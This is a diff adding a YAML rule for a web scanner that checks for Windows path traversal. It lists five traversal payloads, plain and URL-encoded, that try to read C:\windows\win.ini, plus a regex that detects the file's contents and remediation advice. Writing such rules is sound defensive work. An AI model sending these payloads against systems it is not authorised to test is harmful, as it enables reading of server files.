@@ -1,0 +1,22 @@
+
+id: path-traversal-windows
+name: Path traversal (Windows)
+type: active
+run_for: parameter
+severity: high
+confidence: certain
+tags: [lfi, traversal]
+description: A Windows traversal sequence in the parameter returned the contents of C:\windows\win.ini.
+remediation: Map user input to an allow-list of files; never use it in a file path.
+payloads:
+  - "..\\..\\..\\..\\..\\..\\windows\\win.ini"
+  - "....\\\\....\\\\....\\\\....\\\\windows\\win.ini"
+  - "..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini"
+  - "C:\\windows\\win.ini"
+  - "..%255c..%255c..%255c..%255cwindows%255cwin.ini"
+insert: replace
+match:
+  - where: response.body
+    regex: '(?i)\[(fonts|extensions|mci extensions|files)\]'
+    absent_in_baseline: true
+report: "{{payload}} in {{param}} returned C:\\windows\\win.ini ({{match}})."
